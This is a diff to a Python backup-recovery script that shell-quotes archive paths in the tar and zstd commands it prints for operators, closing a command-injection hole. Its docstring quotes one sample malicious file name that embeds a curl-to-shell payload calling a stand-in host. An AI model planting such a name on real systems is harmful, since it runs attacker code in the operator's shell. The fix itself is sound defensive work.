@@ -38,6 +38,7 @@ import hmac
 import json
 import os
 import re
+import shlex
 import shutil
 import subprocess
 import sys
@@ -662,7 +663,9 @@ def decompress(algo, src, dst):
                 w.write(mod.decompress(r.read()))
         return True
     if shutil.which("zstd"):
-        subprocess.run(["zstd", "-d", "-q", "-f", "-o", dst, src], check=True)
+        # Absolute, so a path taken from an archive's name that starts with "-"
+        # is never read by zstd as an option.
+        subprocess.run(["zstd", "-d", "-q", "-f", "-o", os.path.abspath(dst), os.path.abspath(src)], check=True)
         return True
     return False
 
@@ -728,8 +731,8 @@ def recover_app_backup(args, master):
         os.replace(tmp_out, out_path)
         print("\nRecovered: %s" % out_path)
         print("It contains DockBack's own database:")
-        print("  tar -tf %s   # manifest.json, dockback.db" % out_path)
-        print("  tar -xf %s" % out_path)
+        print("  tar -tf %s   # manifest.json, dockback.db" % shell_word(out_path))
+        print("  tar -xf %s" % shell_word(out_path))
     except BaseException:
         if os.path.exists(tmp_out):
             os.remove(tmp_out)
@@ -739,6 +742,20 @@ def recover_app_backup(args, master):
 # --------------------------------------------------------------------------
 # main
 # --------------------------------------------------------------------------
+
+def shell_word(path):
+    """A path as one word that a shell reads back unchanged, for the commands
+    this tool prints for the operator to copy.
+
+    The default output path comes from the archive's file name, and anyone who
+    can write to the backup storage can rename an archive. Printed bare, a name
+    such as `x$(curl evil|sh).dback` ran its payload in the operator's shell
+    when the printed command was pasted. A name that starts with "-" is also
+    given a "./" so that tar and zstd do not take it for an option."""
+    if path.startswith("-"):
+        path = "./" + path
+    return shlex.quote(path)
+
 
 def _decrypt_one_to_tar(dback_path, manifest, master, out_tar, private_key=None):
     """Decrypt+decompress a single .dback to a plain tar at out_tar."""
@@ -1043,8 +1060,8 @@ def main():
             if os.path.exists(tmp_out):
                 os.remove(tmp_out)
             print("\nRecovered: %s" % out_path)
-            print("List contents:  tar -tf %s" % out_path)
-            print("Extract all:    tar -xf %s" % out_path)
+            print("List contents:  tar -tf %s" % shell_word(out_path))
+            print("Extract all:    tar -xf %s" % shell_word(out_path))
             return
         algo = sniffed
         print("Decompressing (%s)…" % algo)
@@ -1052,8 +1069,8 @@ def main():
             os.replace(tmp_out, out_path)
             os.remove(tmp_compressed)
             print("\nRecovered: %s" % out_path)
-            print("List contents:  tar -tf %s" % out_path)
-            print("Extract all:    tar -xf %s" % out_path)
+            print("List contents:  tar -tf %s" % shell_word(out_path))
+            print("Extract all:    tar -xf %s" % shell_word(out_path))
         else:
             # No zstd available — keep the compressed tar and tell the user the
             # one command that finishes the job.
@@ -1064,8 +1081,8 @@ def main():
             print("\nDecrypted, but this machine has no zstd to decompress it.")
             print("Recovered (compressed): %s" % compressed_path)
             print("Finish with either:")
-            print("  zstd -d %s -o %s" % (compressed_path, out_path))
-            print("  tar --zstd -xf %s" % compressed_path)
+            print("  zstd -d %s -o %s" % (shell_word(compressed_path), shell_word(out_path)))
+            print("  tar --zstd -xf %s" % shell_word(compressed_path))
     except SystemExit:
         for p in (tmp_compressed, tmp_out):
             if os.path.exists(p):
